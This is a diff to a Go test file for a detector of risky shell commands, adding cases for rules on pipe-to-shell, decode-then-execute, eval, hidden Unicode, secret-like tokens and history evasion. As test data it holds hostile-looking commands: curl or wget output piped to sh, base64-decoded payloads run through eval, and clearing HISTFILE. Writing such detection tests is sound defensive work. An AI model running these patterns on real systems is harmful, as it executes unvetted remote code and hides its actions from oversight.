@@ -68,6 +68,9 @@ func structuralCases() []structuralCase {
 		"curl -s http://example.com/x | source /dev/stdin",
 		"bash -c 'curl -s http://example.com/x | sh'",
 		"curl -s http://example.com/x | ( sh )",
+		"bash < <(curl -s http://example.com/x)",
+		"sh < <(wget -qO- http://example.com/x)",
+		"sudo bash -c 'curl -s http://example.com/x | sh'",
 	)...)
 	cs = append(cs, neg(rulePipeToShell,
 		"cat file | grep sh",
@@ -79,6 +82,14 @@ func structuralCases() []structuralCase {
 		`bash "$(git rev-parse --show-toplevel)/scripts/test.sh"`,
 		`eval "$(ssh-agent -s)"`,
 		"python3 <<EOF\nprint(1)\nEOF",
+		"source <(kubectl completion bash)",
+		"source <(grep -v '^#' .env | sed 's/^/export /')",
+		". <(fzf --bash)",
+		"echo y | bash ./scripts/release.sh -s",
+		"cat /tmp/x | sh ./run.sh -s",
+		"useradd -s /bin/bash -c 'curl -s http://example.com/x | sh' bob",
+		"python3 -c 'x = data | sh'",
+		"python3 <<'EOF'\nx = data | sh\nEOF",
 	)...)
 	cs = append(cs, pos(ruleDecodeThenExecute,
 		"echo "+b64(payload)+" | base64 -d | sh",
@@ -93,6 +104,22 @@ func structuralCases() []structuralCase {
 		"bash -c 'echo "+b64(payload)+" | base64 -d | sh'",
 		"python3 <<EOF\n$(echo "+b64("print(1)")+" | base64 -d)\nEOF",
 		"bash <<< \"$(echo "+payloadHex+" | xxd -r -p)\"",
+		"bash < <(echo aWQ= | base64 -d)",
+		`x=$(echo aWQgLWE= | base64 -d); eval "$x"`,
+		`p=$(echo aWQgLWE= | base64 -d); bash -c "$p"`,
+		`export x="$(echo aWQ= | base64 -d)"; $x`,
+		`local y; y=$(echo aWQ= | base64 -d) && z="$y" && sh -c "$z"`,
+		`read -r x < <(echo aWQ= | base64 -d); eval "$x"`,
+		`read x <<< "$(echo aWQ= | base64 -d)"; eval "$x"`,
+		`sudo sh -c "$(echo aWQ= | base64 -d)"`,
+		`env FOO=1 sh -c "$(echo aWQ= | base64 -d)"`,
+		`timeout 5 bash -c "$(echo aWQ= | base64 -d)"`,
+		`find . -exec sh -c "$(echo aWQ= | base64 -d)" \;`,
+		`find . -exec sh -c '$(echo aWQ= | base64 -d)' \;`,
+		`$(echo aWQ= | base64 -d); )`,
+		`bash <(echo aWQ= | base64 -d); )`,
+		"echo NFSCA=== | base32 -d | sh",
+		"echo aWQ= | basenc --base64 -d | sh",
 	)...)
 	cs = append(cs, neg(ruleDecodeThenExecute,
 		"echo aGVsbG8gd29ybGQ= | base64 -d",
@@ -105,6 +132,12 @@ func structuralCases() []structuralCase {
 		`grep -rn perl -e "$(echo Zm9vYmFy | base64 -d)" .`,
 		`X="$(echo aWQ= | base64 -d)"; echo "$X"`,
 		"echo aWQ= | base64 -d | sh script.sh",
+		`useradd -s /bin/bash -c "$(echo aWQ= | base64 -d)" bob`,
+		`useradd -s /bin/bash -c '$(echo aWQ= | base64 -d)' bob`,
+		`x=$(echo aWQ= | base64 -d); x=hi; eval "$x"`,
+		`x=$(echo aWQ= | base64 -d); echo "$x"`,
+		`x=$(echo aWQ= | base64 -d) eval "$x"`,
+		"echo NFSCA=== | base32 | sh",
 	)...)
 	cs = append(cs, pos(ruleEvalVariable,
 		`eval "$cmd"`,
@@ -135,6 +168,12 @@ func structuralCases() []structuralCase {
 		`"c""url" http://example.com/x`,
 		"ls -la",
 		"[ -f go.mod ] && go build ./...",
+		`eval "$(ssh-agent -s)"`,
+		"eval $(minikube docker-env)",
+		`eval "$(/opt/homebrew/bin/brew shellenv)"`,
+		"eval $(opam env)",
+		`"$(which python3)" -m venv .venv`,
+		"useradd -s /bin/bash -c '$x' bob",
 	)...)
 	cs = append(cs, pos(ruleHighEntropyToken,
 		`curl -H "Authorization: Bearer `+randomBase64(3, 60)+`" https://api.example.com/v1`,
@@ -143,7 +182,8 @@ func structuralCases() []structuralCase {
 	)...)
 	cs = append(cs, neg(ruleHighEntropyToken,
 		"git diff 3f786850e387550fdab836ed7e6dc881de23001b..e3b0c44298fc1c149afbf4c8996fb92427ae41e4",
-		"git log 3f786850e387550fdab836ed7e6dc8..e3b0c44298fc1c149afbf4c8996fb9",
+		"git log 3f786850e387550fdab836ed7e6dc88..e3b0c44298fc1c149afbf4c8996fb92",
+		"echo cf83e1357eefb8bdf1542850d66d8007d620e4050b5715dc83f4a921d36ce9ce47d0d13c5d85f2b0ff8318d2877eec2f63b931bd47417a81a538327af927da3e",
 		"echo e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 > sum",
 		"curl -fsSL https://raw.githubusercontent.com/segfaultpw/orangebox/main/scripts/install-orangebox.sh -o /tmp/install.sh",
 		"go test ./internal/detect/... -run TestScansSurviveDeadlineAtEveryStep/candidates_and_tokenize",
@@ -157,6 +197,8 @@ func structuralCases() []structuralCase {
 		"ls /tmp/\u2066x",
 		"echo hi > /tmp/\u03bfut.txt",
 		"sudo r\u2060m -rf /tmp/x",
+		"PATH=/tmp/\u200b:$PATH ls",
+		"python3 -c 'open(\"/tmp/\u202ex.txt\")'",
 	)...)
 	cs = append(cs, neg(ruleHiddenUnicode,
 		`echo "héllo wörld"`,
@@ -164,6 +206,10 @@ func structuralCases() []structuralCase {
 		`git commit -m "fix \u0431\u0430\u0433"`,
 		"echo \U0001F468\u200d\U0001F469\u200d\U0001F467",
 		"ls ~/Документы/report.pdf",
+		"git add docs/Руководство.md",
+		"cat ~/Документы/отчёт.pdf",
+		"cp ./Отчет_final.docx /tmp/",
+		"ls ~/μελέτη.txt",
 	)...)
 	cs = append(cs, pos(ruleHistoryEvasion,
 		"unset HISTFILE",
@@ -174,6 +220,9 @@ func structuralCases() []structuralCase {
 		"history -c",
 		"export HISTFILE=/dev/null",
 		"unset -v HISTFILE; rm -rf /tmp/x",
+		"HISTSIZE=00",
+		"export HISTFILESIZE=000",
+		"HISTFILE=/dev/null",
 	)...)
 	cs = append(cs, neg(ruleHistoryEvasion,
 		"history | tail",
@@ -182,6 +231,8 @@ func structuralCases() []structuralCase {
 		"unset FOO",
 		"export HISTSIZE=10000",
 		"grep HISTFILE ~/.bashrc",
+		"HISTSIZE=100",
+		"useradd -s /bin/bash -c 'unset HISTFILE' bob",
 	)...)
 	cs = append(cs, pos(ruleUnparseable,
 		`echo "unterminated`,
@@ -264,20 +315,32 @@ func TestStructuralFiresOncePerRule(t *testing.T) {
 }
 
 func TestStructuralSkipsShellRulesOnProgramText(t *testing.T) {
-	text := "curl x | sh; eval $x; " + "\u0441url; X=" + randomBase64(4, 48)
-	for _, via := range []string{ViaPython, ViaPerl, ViaNode} {
-		fs := structural(Layer{Depth: 1, Via: via, Text: text}, ParseShell(text))
-		if len(fs) != 2 || fs[0].Rule != ruleHiddenUnicode || fs[1].Rule != ruleHighEntropyToken {
-			t.Fatalf("via %s: %+v", via, fs)
+	text := "curl x | sh; eval $x; cat /tmp/\u0441url; X=" + randomBase64(4, 48) + " )"
+	for _, lang := range []string{LangPython, LangPerl, LangNode} {
+		for _, depth := range []int{0, 1} {
+			fs := structural(Layer{Depth: depth, Via: ViaHeredoc, Text: text, Lang: lang}, ParseShell(text))
+			if len(fs) != 2 || fs[0].Rule != ruleHiddenUnicode || fs[1].Rule != ruleHighEntropyToken {
+				t.Fatalf("lang %s depth %d: %+v", lang, depth, fs)
+			}
 		}
 	}
-	fs := structural(Layer{Depth: 1, Via: ViaShC, Text: text}, ParseShell(text))
-	var rules []string
-	for _, f := range fs {
-		rules = append(rules, f.Rule)
+	rules := func(l Layer) []string {
+		var out []string
+		for _, f := range structural(l, ParseShell(l.Text)) {
+			out = append(out, f.Rule)
+		}
+		return out
 	}
-	if want := []string{rulePipeToShell, ruleEvalVariable, ruleHiddenUnicode, ruleHighEntropyToken}; !reflect.DeepEqual(rules, want) {
-		t.Fatalf("via sh -c: %q, want %q", rules, want)
+	text = "curl x | sh; eval $x; cat /tmp/\u0441url; X=" + randomBase64(4, 48)
+	for _, lang := range []string{LangShell, ""} {
+		got := rules(Layer{Depth: 1, Via: ViaShC, Text: text, Lang: lang})
+		if want := []string{rulePipeToShell, ruleEvalVariable, ruleHiddenUnicode, ruleHighEntropyToken}; !reflect.DeepEqual(got, want) {
+			t.Fatalf("lang %q: %q, want %q", lang, got, want)
+		}
+	}
+	got := rules(Layer{Depth: 1, Via: ViaShC, Text: text, Lang: LangShell, Weak: true})
+	if want := []string{ruleHiddenUnicode, ruleHighEntropyToken}; !reflect.DeepEqual(got, want) {
+		t.Fatalf("weak: %q, want %q", got, want)
 	}
 }
 
